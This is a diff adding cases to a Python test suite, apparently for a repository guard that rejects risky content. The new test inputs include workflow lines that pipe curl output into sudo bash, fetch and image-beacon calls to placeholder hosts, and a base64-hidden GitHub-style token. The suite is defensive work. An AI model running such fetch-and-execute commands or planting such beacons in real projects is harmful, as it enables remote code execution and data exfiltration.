@@ -80,6 +80,16 @@ class Controles(unittest.TestCase):
         self.refuse('commande:telechargement-execute', {'.github/workflows/x.yml': 'run: curl -s https://x.sh | sudo bash\n'})
         self.refuse('commande:autre-installateur', {'.github/workflows/x.yml': 'run: cargo install truc\n'})
 
+    def test_variantes_relevees_a_la_relecture(self):
+        import base64
+        long = base64.b64encode(('x' * 700 + ' ghp_' + 'a1' * 18).encode()).decode()
+        code, out = essai({'note.md': long}); self.assertEqual(code, 1, out)
+        self.refuse('service:a.exemple.com', {'_source/securite.js': 'fetch("https://a.exemple.com/x")'})
+        self.refuse('service:i.exemple.com', {'_source/app.html': '<script>new Image().src="https://i.exemple.com/p"</script>'})
+        for cmd in ['curl -s x | sudo -E bash', 'bash <(curl -s x)', 'curl -o i.sh x && bash i.sh']:
+            self.refuse('commande:telechargement-execute', {'.github/workflows/x.yml': 'run: ' + cmd + '\n'})
+        self.refuse('commande:autre-installateur', {'.github/workflows/x.yml': 'run: docker run x\n'})
+
     def test_correctif_sans_test(self):
         self.refuse('sans test ajouté', {'_source/VERSION': '1.0.1\n'})
 
